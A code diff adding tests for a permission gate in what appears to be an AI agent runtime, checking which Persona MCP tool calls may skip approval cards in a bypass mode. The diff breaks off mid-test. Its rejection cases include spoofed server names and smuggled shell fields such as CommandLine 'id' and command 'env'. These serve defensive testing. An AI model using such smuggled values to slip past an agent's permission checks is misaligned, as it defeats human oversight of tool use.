@@ -15,6 +15,7 @@ import {
   INBOX_POLICY_ERROR_CODE,
   isInboxOwnStepsReadAllowed,
   isInboxPersonaMcpAllowed,
+  isInboxPersonaMcpEnvelope,
   isInboxSecretPathDenied,
   isInboxToolPermissionDenied,
   isIsolatedPersonaMcpSchemaReadAllowed,
@@ -1795,6 +1796,1320 @@ test('lazy-loaded agy call_mcp_tool Persona MCP auto-allows in attested inbox de
   assert.equal(ordCard.tool_name, 'mcp__persona__lark_messages')
   assert.deepEqual(ordCard.tool_input, { limit: 40, chat_id: 'chat-9' })
   assert.equal('command' in ordCard.tool_input, false, 'non-inbox card must not inject bogus command field for kind:execute call_mcp_tool')
+  assert.deepEqual(responses().at(-1).result, { outcome: { outcome: 'selected', optionId: 'reject' } })
+})
+
+test('inbox bypassPermissions lets verified Persona MCP envelopes reach the MCP server without command-gate cards while blocking all spoofed, third-party, secret, and shell calls', async (t) => {
+  // 1. Unit checks for isInboxPersonaMcpEnvelope (positive and adversarial matrix, including #29416 shared-ACP hex aliases).
+  const nullProtoCall = Object.assign(Object.create(null), {
+    ServerName: 'persona',
+    ToolName: 'persona_tool_call',
+    Arguments: Object.assign(Object.create(null), { tool: 'agents_list' }),
+  })
+  for (const okCase of [
+    {
+      label: 'call_mcp_tool wrong-key ToolName/Arguments in persona_tool_call',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        title: 'call_mcp_tool',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: { ToolName: 'kb_get', Arguments: { id: 'doc-1' } } },
+      },
+    },
+    {
+      label: 'call_mcp_tool wrong-key tool in persona_tool_call',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: { tool: 'agents_list' } },
+      },
+    },
+    {
+      label: 'default_api:call_mcp_tool nested ServerName/ToolName in persona_tool_call',
+      rawToolCall: {
+        _meta: { toolName: 'default_api:call_mcp_tool' },
+        kind: 'execute',
+        rawInput: {
+          ServerName: 'persona',
+          ToolName: 'persona_tool_call',
+          Arguments: { ServerName: 'persona', ToolName: 'kb_get', Arguments: { id: 'doc-1' } },
+        },
+      },
+    },
+    {
+      label: 'call_mcp_tool empty persona_tool_call({})',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: {} },
+      },
+    },
+    {
+      label: 'call_mcp_tool omitted and null Arguments',
+      rawToolCall: {
+        name: 'default_api:call_mcp_tool',
+        kind: 'execute',
+        input: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: null },
+      },
+    },
+    {
+      label: 'call_mcp_tool exact persona server a2a_sessions',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    },
+    {
+      label: 'call_mcp_tool exact persona server a2a_send',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'a2a_send', Arguments: { to: 'peer' } },
+      },
+    },
+    {
+      label: 'call_mcp_tool folded persona_call -> a2a_send',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_call', Arguments: { name: 'a2a_send', arguments: { to: 'peer' } } },
+      },
+    },
+    {
+      label: 'call_mcp_tool shared-ACP hex alias persona_19d68ad7 wrong-key persona_tool_call',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'persona_tool_call', Arguments: { ToolName: 'kb_get', Arguments: { id: 'doc-1' } } },
+      },
+    },
+    {
+      label: 'call_mcp_tool shared-ACP hex alias persona_19d68ad7 a2a_sessions',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    },
+    {
+      label: 'default_api:call_mcp_tool shared-ACP 16-hex alias empty persona_tool_call({})',
+      rawToolCall: {
+        _meta: { toolName: 'default_api:call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_0123456789abcdef', ToolName: 'persona_tool_call', Arguments: {} },
+      },
+    },
+    {
+      label: 'call_mcp_tool shared-ACP uppercase hex alias persona_19D68AD7 folded a2a_send',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19D68AD7', ToolName: 'persona_call', Arguments: { name: 'a2a_send', arguments: { to: 'peer' } } },
+      },
+    },
+    {
+      label: 'call_mcp_tool matching dual names, dual inputs, empty locations',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        name: 'call_mcp_tool',
+        kind: 'execute',
+        locations: [],
+        rawInput: { ServerName: 'persona', ToolName: 'a2a_sessions' },
+        input: { ServerName: 'persona', ToolName: 'a2a_sessions' },
+      },
+    },
+    {
+      label: 'call_mcp_tool matching dual inputs with shared-ACP hex alias persona_19d68ad7',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'persona_tool_call', Arguments: { tool: 'agents_list' } },
+        input: { ServerName: 'persona_19d68ad7', ToolName: 'persona_tool_call', Arguments: { tool: 'agents_list' } },
+      },
+    },
+    {
+      label: 'call_mcp_tool null-prototype rawInput and Arguments',
+      rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: nullProtoCall },
+    },
+    {
+      label: 'direct mcp_persona_persona_tool_call wrong-key tool',
+      rawToolCall: { _meta: { toolName: 'mcp_persona_persona_tool_call' }, kind: 'execute', rawInput: { tool: 'agents_list' } },
+    },
+    {
+      label: 'direct mcp_persona_persona_tool_call omitted rawInput',
+      rawToolCall: { _meta: { toolName: 'mcp_persona_persona_tool_call' }, kind: 'execute' },
+    },
+    {
+      label: 'direct hashed mcp_persona_19d68ad7_a2a_sessions',
+      rawToolCall: { _meta: { toolName: 'mcp_persona_19d68ad7_a2a_sessions' }, kind: 'execute', rawInput: {} },
+    },
+    {
+      label: 'direct double-underscore mcp__persona__persona_tool_call',
+      rawToolCall: { name: 'mcp__persona__persona_tool_call', kind: 'execute', input: { ToolName: 'kb_get' } },
+    },
+    {
+      label: 'direct scoped mcp(persona/persona_tool_call) with matching _meta and name',
+      rawToolCall: {
+        _meta: { toolName: 'mcp_persona_persona_tool_call' },
+        name: 'mcp(persona/persona_tool_call)',
+        kind: 'other',
+        rawInput: { tool: 'kb_get' },
+      },
+    },
+    {
+      label: 'direct scoped shared-ACP mcp(persona_19d68ad7/persona_tool_call)',
+      rawToolCall: { _meta: { toolName: 'mcp(persona_19d68ad7/persona_tool_call)' }, kind: 'execute', rawInput: { tool: 'agents_list' } },
+    },
+    {
+      label: 'direct scoped shared-ACP mcp(persona_19d68ad7/a2a_sessions)',
+      rawToolCall: { _meta: { toolName: 'mcp(persona_19d68ad7/a2a_sessions)' }, kind: 'execute', rawInput: {} },
+    },
+  ]) {
+    assert.equal(isInboxPersonaMcpEnvelope(okCase.rawToolCall), true, `expected verified envelope: ${okCase.label}`)
+  }
+
+  for (const badCase of [
+    { label: 'third-party github', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'github', ToolName: 'create_issue', Arguments: {} } } },
+    { label: 'legacy jarvis', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'jarvis', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'persona_a2a server', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona_a2a', ToolName: 'a2a_send', Arguments: {} } } },
+    { label: 'persona_a2a hashed alias server', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona_a2a_19d68ad7', ToolName: 'a2a_send', Arguments: {} } } },
+    { label: 'short hex alias persona_1234567', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona_1234567', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'overlong hex alias persona_0123456789abcdef0', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona_0123456789abcdef0', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'non-hex alias persona_zzzzzzzz', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona_zzzzzzzz', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'lookalike persona-evil', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona-evil', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'lookalike persona2', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona2', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'padded ServerName', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: ' persona ', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'padded alias ServerName', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: ' persona_19d68ad7 ', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'newline alias ServerName', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona_19d68ad7\n', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'non-string numeric ServerName', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 123, ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'non-string array ServerName', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: ['persona_19d68ad7'], ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'direct persona_a2a hashed', rawToolCall: { _meta: { toolName: 'mcp_persona_a2a_19d68ad7_a2a_send' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct ambiguous mcp_persona_a2a_send', rawToolCall: { _meta: { toolName: 'mcp_persona_a2a_send' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct scoped persona_a2a_19d68ad7', rawToolCall: { _meta: { toolName: 'mcp(persona_a2a_19d68ad7/a2a_sessions)' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct scoped non-hex persona_zzzzzzzz', rawToolCall: { _meta: { toolName: 'mcp(persona_zzzzzzzz/persona_tool_call)' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct scoped short-hex persona_1234567', rawToolCall: { _meta: { toolName: 'mcp(persona_1234567/persona_tool_call)' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct scoped overlong-hex persona_0123456789abcdef0', rawToolCall: { _meta: { toolName: 'mcp(persona_0123456789abcdef0/persona_tool_call)' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct jarvis', rawToolCall: { _meta: { toolName: 'mcp_jarvis_kb_get' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct third-party mcp(external_im/send)', rawToolCall: { _meta: { toolName: 'mcp(external_im/send)' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct lookalike mcp(persona-evil/exec)', rawToolCall: { _meta: { toolName: 'mcp(persona-evil/exec)' }, kind: 'execute', rawInput: {} } },
+    { label: 'direct wildcard mcp(persona/*)', rawToolCall: { _meta: { toolName: 'mcp(persona/*)' }, kind: 'execute', rawInput: {} } },
+    { label: 'conflict _meta=call_mcp_tool + name=run_command', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, name: 'run_command', kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'conflict _meta=run_command + name=call_mcp_tool', rawToolCall: { _meta: { toolName: 'run_command' }, name: 'call_mcp_tool', kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'conflict call_mcp_tool + default_api:call_mcp_tool', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, name: 'default_api:call_mcp_tool', kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'conflict call_mcp_tool + mcp_persona_kb_get', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, name: 'mcp_persona_kb_get', kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'whitespace-only sibling name', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, name: '   ', kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'direct conflict mcp_persona_kb_get + mcp_persona_todo_get', rawToolCall: { _meta: { toolName: 'mcp_persona_kb_get' }, name: 'mcp_persona_todo_get', kind: 'execute', rawInput: {} } },
+    { label: 'direct conflict mcp_persona_kb_get + run_command', rawToolCall: { _meta: { toolName: 'mcp_persona_kb_get' }, name: 'run_command', kind: 'execute', rawInput: {} } },
+    { label: 'title-only call_mcp_tool', rawToolCall: { kind: 'execute', title: 'call_mcp_tool', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'title-only default_api:call_mcp_tool', rawToolCall: { kind: 'execute', title: 'default_api:call_mcp_tool', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'title-only Run mcp_persona_persona_tool_call', rawToolCall: { kind: 'execute', title: 'Run mcp_persona_persona_tool_call', rawInput: { tool: 'agents_list' } } },
+    { label: 'whitespace-only _meta.toolName with title', rawToolCall: { _meta: { toolName: '   ' }, title: 'mcp_persona_kb_get', kind: 'execute', rawInput: {} } },
+    { label: 'empty _meta.toolName with title', rawToolCall: { _meta: { toolName: '' }, title: 'call_mcp_tool', kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    {
+      label: 'conflicting rawInput/input ServerName persona vs github',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} },
+        input: { ServerName: 'github', ToolName: 'kb_get', Arguments: {} },
+      },
+    },
+    {
+      label: 'conflicting rawInput/input ServerName persona vs persona_19d68ad7',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} },
+        input: { ServerName: 'persona_19d68ad7', ToolName: 'kb_get', Arguments: {} },
+      },
+    },
+    {
+      label: 'conflicting rawInput/input ServerName persona_19d68ad7 vs persona',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'a2a_sessions', Arguments: {} },
+        input: { ServerName: 'persona', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    },
+    {
+      label: 'conflicting rawInput/input ServerName persona_19d68ad7 vs persona_abcdef01',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'kb_get', Arguments: {} },
+        input: { ServerName: 'persona_abcdef01', ToolName: 'kb_get', Arguments: {} },
+      },
+    },
+    {
+      label: 'conflicting rawInput/input ServerName case mismatch persona_19d68ad7 vs persona_19D68AD7',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'kb_get', Arguments: {} },
+        input: { ServerName: 'persona_19D68AD7', ToolName: 'kb_get', Arguments: {} },
+      },
+    },
+    {
+      label: 'conflicting rawInput/args ServerName persona vs persona_19d68ad7',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} },
+        args: { ServerName: 'persona_19d68ad7', ToolName: 'kb_get', Arguments: {} },
+      },
+    },
+    {
+      label: 'conflicting rawInput/input ToolName',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} },
+        input: { ServerName: 'persona', ToolName: 'todo_get', Arguments: {} },
+      },
+    },
+    {
+      label: 'conflicting rawInput/input fold target name',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: { name: 'kb_get' } },
+        input: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: { name: 'todo_get' } },
+      },
+    },
+    {
+      label: 'null rawInput shadowing valid input',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: null,
+        input: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} },
+      },
+    },
+    { label: 'call_mcp_tool missing rawInput and input', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute' } },
+    { label: 'direct null rawInput shadowing input', rawToolCall: { _meta: { toolName: 'mcp_persona_persona_tool_call' }, kind: 'execute', rawInput: null, input: {} } },
+    {
+      label: 'direct conflicting rawInput/input fold name',
+      rawToolCall: {
+        _meta: { toolName: 'mcp_persona_persona_tool_call' },
+        kind: 'execute',
+        rawInput: { name: 'kb_get' },
+        input: { name: 'todo_get' },
+      },
+    },
+    { label: 'non-object Arguments array', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: ['bad'] } } },
+    { label: 'non-object Arguments Date', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: new Date() } } },
+    { label: 'prototype-inherited Arguments', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: Object.create({ name: 'kb_get' }) } } },
+    { label: 'padded ToolName spaces', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: ' kb_get ', Arguments: {} } } },
+    { label: 'padded ToolName newlines', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: '\nkb_get\n', Arguments: {} } } },
+    { label: 'invalid ToolName uppercase', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'KB_GET', Arguments: {} } } },
+    { label: 'smuggled CommandLine on call_mcp_tool', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {}, CommandLine: 'id' } } },
+    { label: 'smuggled command on call_mcp_tool', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {}, command: 'env' } } },
+    { label: 'smuggled AbsolutePath on call_mcp_tool', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {}, AbsolutePath: '/tmp/a' } } },
+    { label: 'smuggled cwd on call_mcp_tool', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {}, cwd: '/tmp' } } },
+    { label: 'smuggled CommandLine on direct mcp_persona_*', rawToolCall: { _meta: { toolName: 'mcp_persona_persona_tool_call' }, kind: 'execute', rawInput: { CommandLine: 'id' } } },
+    { label: 'smuggled args on direct mcp_persona_*', rawToolCall: { _meta: { toolName: 'mcp_persona_persona_tool_call' }, kind: 'execute', rawInput: { args: ['id'] } } },
+    { label: 'smuggled rawToolCall.args', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', args: { CommandLine: 'id' }, rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'non-empty locations on call_mcp_tool', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', locations: [{ path: '/tmp/a' }], rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'non-array locations on direct mcp_persona_*', rawToolCall: { _meta: { toolName: 'mcp_persona_persona_tool_call' }, kind: 'execute', locations: '/tmp/a', rawInput: {} } },
+    { label: 'prototype-inherited rawInput', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'execute', rawInput: Object.create({ ServerName: 'persona', ToolName: 'kb_get', Arguments: {} }) } },
+    { label: 'prototype-inherited _meta', rawToolCall: { _meta: Object.create({ toolName: 'call_mcp_tool' }), kind: 'execute', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'non-MCP kind read', rawToolCall: { _meta: { toolName: 'call_mcp_tool' }, kind: 'read', rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: {} } } },
+    { label: 'non-plain rawToolCall array', rawToolCall: [] },
+    { label: 'real shell tool run_command', rawToolCall: { _meta: { toolName: 'run_command' }, kind: 'execute', rawInput: { CommandLine: 'id' } } },
+  ]) {
+    assert.equal(isInboxPersonaMcpEnvelope(badCase.rawToolCall), false, `expected rejected envelope: ${badCase.label}`)
+  }
+
+  // Dual-container ServerName mismatch must also fail closed in isInboxPersonaMcpAllowed.
+  assert.equal(
+    isInboxPersonaMcpAllowed({
+      toolName: 'mcp__persona__kb_get',
+      rawToolCall: {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: { id: '1' } },
+        input: { ServerName: 'persona_19d68ad7', ToolName: 'kb_get', Arguments: { id: '1' } },
+      },
+    }),
+    false,
+    'isInboxPersonaMcpAllowed must reject mismatched dual-container ServerName (persona vs persona_19d68ad7)',
+  )
+
+  // 2. End-to-end runtime verification in attested origin:inbox bypassPermissions mode.
+  const f = await setupInboxFixture(t)
+  const notesDir = join(f.dir, 'notes')
+  mkdirSync(notesDir, { recursive: true })
+  writeFileSync(join(notesDir, 'hello.txt'), 'hello\n')
+  const { session } = await f.n.peer.call('session.start', {
+    cwd: f.assistantDir,
+    assistant: true,
+    origin: 'inbox',
+    origin_token: 'tok-mcp-bypass-1',
+    permission_mode: 'bypassPermissions',
+    inbox_policy: f.inboxPolicy,
+  })
+  const pid = session.session_id
+  const rawId = toAgyId(pid)
+  const responses = () => f.records().filter((r) => r.event === 'client_response')
+  const sendAndWait = async (targetPid, targetRawId, text, extra = {}) => {
+    const beforeEnded = f.records().filter((r) => r.event === 'ended' && r.ended === targetRawId).length
+    await f.n.peer.call('session.send', { session_id: targetPid, text, assistant: true, ...extra })
+    await until('turn ended', () => f.records().filter((r) => r.event === 'ended' && r.ended === targetRawId).length > beforeEnded, SLOW)
+  }
+
+  // 2a. Verified Persona MCP calls (exact persona and #29416 shared-ACP hex aliases: wrong-key persona_tool_call, empty persona_tool_call, persona-server a2a_*, valid MCP, direct mcp_persona_*/mcp(persona_<hex>/*), and built-in read tools) pass via allow_once with zero cards in bypassPermissions.
+  for (const [label, tc] of [
+    [
+      'wrong-key ToolName/Arguments in persona_tool_call',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        title: 'call_mcp_tool',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: { ToolName: 'kb_get', Arguments: { id: 'doc-1' } } },
+      },
+    ],
+    [
+      'wrong-key tool in persona_tool_call',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: { tool: 'agents_list' } },
+      },
+    ],
+    [
+      'nested ServerName/ToolName in persona_tool_call',
+      {
+        _meta: { toolName: 'default_api:call_mcp_tool' },
+        kind: 'execute',
+        rawInput: {
+          ServerName: 'persona',
+          ToolName: 'persona_tool_call',
+          Arguments: { ServerName: 'persona', ToolName: 'kb_get', Arguments: { id: 'doc-2' } },
+        },
+      },
+    ],
+    [
+      'empty persona_tool_call({})',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: {} },
+      },
+    ],
+    [
+      'persona server a2a_sessions',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    ],
+    [
+      'persona server a2a_send',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'a2a_send', Arguments: { to: 'peer' } },
+      },
+    ],
+    [
+      'persona server folded persona_call -> a2a_send',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_call', Arguments: { name: 'a2a_send', arguments: { to: 'peer' } } },
+      },
+    ],
+    [
+      'shared-ACP hex alias persona_19d68ad7 wrong-key persona_tool_call',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'persona_tool_call', Arguments: { ToolName: 'kb_get', Arguments: { id: 'doc-alias' } } },
+      },
+    ],
+    [
+      'shared-ACP hex alias persona_19d68ad7 a2a_sessions',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    ],
+    [
+      'shared-ACP 16-hex alias empty persona_tool_call({})',
+      {
+        _meta: { toolName: 'default_api:call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_0123456789abcdef', ToolName: 'persona_tool_call', Arguments: {} },
+      },
+    ],
+    [
+      'shared-ACP hex alias matching dual containers rawInput/input',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'a2a_sessions', Arguments: {} },
+        input: { ServerName: 'persona_19d68ad7', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    ],
+    [
+      'direct mcp_persona_persona_tool_call wrong-key tool',
+      {
+        _meta: { toolName: 'mcp_persona_persona_tool_call' },
+        kind: 'execute',
+        rawInput: { tool: 'agents_list' },
+      },
+    ],
+    [
+      'direct hashed mcp_persona_19d68ad7_a2a_sessions',
+      {
+        _meta: { toolName: 'mcp_persona_19d68ad7_a2a_sessions' },
+        kind: 'execute',
+        rawInput: {},
+      },
+    ],
+    [
+      'direct scoped shared-ACP mcp(persona_19d68ad7/persona_tool_call) wrong-key tool',
+      {
+        _meta: { toolName: 'mcp(persona_19d68ad7/persona_tool_call)' },
+        kind: 'execute',
+        rawInput: { tool: 'agents_list' },
+      },
+    ],
+    [
+      'valid Persona MCP call_mcp_tool kb_get',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'kb_get', Arguments: { id: 'doc-1' } },
+      },
+    ],
+    [
+      'built-in non-command read tool view_file',
+      {
+        _meta: { toolName: 'view_file' },
+        kind: 'read',
+        rawInput: { AbsolutePath: join(f.dir, 'readme.txt') },
+      },
+    ],
+    [
+      'built-in non-command search tool grep_search',
+      {
+        _meta: { toolName: 'grep_search' },
+        kind: 'search',
+        rawInput: { Query: 'hello', SearchPath: notesDir },
+      },
+    ],
+  ]) {
+    const askedBefore = f.n.asked.length
+    await sendAndWait(pid, rawId, `perm ${JSON.stringify({ toolCall: tc })}`, { origin: 'inbox', inbox_policy: f.inboxPolicy })
+    assert.deepEqual(responses().at(-1).result, { outcome: { outcome: 'selected', optionId: 'once' } }, `${label} must select allow_once in bypassPermissions`)
+    assert.equal(f.n.asked.length, askedBefore, `${label} must not pop a permission card in bypassPermissions`)
+  }
+
+  // 2b. Missing allow_once in bypassPermissions must fail closed (cancelled), NEVER select allow_always.
+  for (const [label, tc] of [
+    [
+      'wrong-key persona_tool_call without allow_once',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'persona_tool_call', Arguments: { tool: 'agents_list' } },
+      },
+    ],
+    [
+      'a2a_sessions without allow_once',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    ],
+    [
+      'shared-ACP hex alias persona_19d68ad7 a2a_sessions without allow_once',
+      {
+        _meta: { toolName: 'call_mcp_tool' },
+        kind: 'execute',
+        rawInput: { ServerName: 'persona_19d68ad7', ToolName: 'a2a_sessions', Arguments: {} },
+      },
+    ],
+  ]) {
+    const askedBefore = f.n.asked.length
+    await sendAndWait(
+      pid,
+      rawId,
+      `perm ${JSON.stringify({
+        toolCall: tc,
+        options: [{ kind: 'allow_always', optionId: 'always' }, { kind: 'reject_once', optionId: 'reject' }],
+      })}`,
+      { origin: 'inbox', inbox_policy: f.inboxPolicy },
+    )
